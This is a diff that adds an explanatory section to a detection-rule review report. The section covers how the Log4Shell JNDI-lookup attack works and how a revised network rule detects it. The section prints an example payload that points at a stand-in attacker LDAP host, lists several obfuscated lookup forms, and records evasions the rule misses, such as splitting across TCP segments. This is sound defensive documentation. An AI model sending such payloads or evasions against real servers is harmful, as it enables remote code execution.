@@ -8,6 +8,28 @@ Rule 77 is meant to catch Log4Shell: a `${jndi:…}` lookup that an attacker put
 
 This is a lab reproduction, not field data. It is not one of the field cases listed in issue #48: it is included so that the false-negative path has a real end-to-end run. The request came with no capture, so the review used the stock check, lab captures, and traces edited or crafted for the purpose (`traces.md`).
 
+## How the attack works and how the rule detects it (added on 2026-11-27, after the run)
+
+_Added for [#62](https://github.com/luongnv89/security-rule-generator/issues/62), after the run: written from the rule files and this report, with sources limited to those already recorded in the repository. Each rule file gained a matching `Attack:` / `Signal:` / `Sources:` header comment; no rule logic changed._
+
+### Rule 77 — Log4Shell (CVE-2021-44228)
+
+**Attack.** The attacker puts a JNDI lookup such as `${jndi:ldap://attacker/x}` in any part of an HTTP request that the server may log: the URI, the User-Agent or another header. When a vulnerable Apache Log4j 2 logs that string it resolves the lookup, contacts the attacker's LDAP or RMI server and loads Java code from it, which gives remote code execution. Attackers nest lookups (`${${::-j}ndi:…}`, `${lower:j}`, `${env:X:-j}`) or URL-encode them to get past string filters.
+
+**Signal.** HTTP, client to server: the first TCP segment of a request (the one that carries the method) holds, after URL-decoding, lower-casing, removing spaces and resolving nested lookups, an open `${` that starts with `jndi:`, whatever the protocol after it. Distinctive because ordinary requests have no reason to carry a JNDI lookup expression; only a request that quotes the string, such as a search for it, looks the same.
+
+**Rule logic.** Event 1 calls the embedded function `em_check_log4shell_request(http.method, tcp.p_payload, tcp.payload_len)` on the packet that carries the request line and scans that segment only, never past `tcp.payload_len`; it URL-decodes, lower-cases, drops spaces, replaces each closed nested lookup by its value and returns 1 when an open `${` starts with `jndi:`. Event 2, on the same packet, only checks `ip.src != ip.dst` to print the addresses. The review changed this: the upstream rule searched only `http.uri` and `http.user_agent` for 16 fixed obfuscated strings (none of them the plain form, two unmatchable), skipped requests without a User-Agent, and cited CVE-2021-44832 instead of CVE-2021-44228.
+
+**Look-alikes.** A request that quotes a lookup, for example a search for the string itself, alerts too, and so does an unclosed `${jndi:` (not tested on real traffic). A reply that quotes the string does not alert, since only request segments are read (crafted documentation download: 0 alerts); benign browsing, text with JNDI words and shell variables gave 0 alerts. Nikto scans, trojan URIs, long User-Agents and an EICAR upload stay silent.
+
+**Evasions.** Measured: a lookup split across two TCP segments is missed, and so is a lookup in a later segment of the request such as a POST body sent after the headers (one crafted trace each, 0 alerts). Not tested: TLS, HTTP/2, HTTP the DPI does not classify, double URL-encoding, Unicode case tricks, and a segment larger than the capture snap length.
+
+**Sources.**
+- Attack: https://nvd.nist.gov/vuln/detail/CVE-2021-44228 — NVD record: JNDI features of Apache Log4j 2 do not protect against attacker-controlled LDAP and other JNDI endpoints, so an attacker who controls a logged string can run code
+- Attack: https://github.com/nhnghia/log4shell-pcaps — the lookup forms (plain, nested, encoded) the rule was measured against
+- Detection: none found — searched: the run's report.md, research.md, README.md and brief.md, landing-page/data/attack-references.json
+
+
 ## Root cause
 
 Class: `logic_error`, with an `attribute_gap` for headers other than the User-Agent.
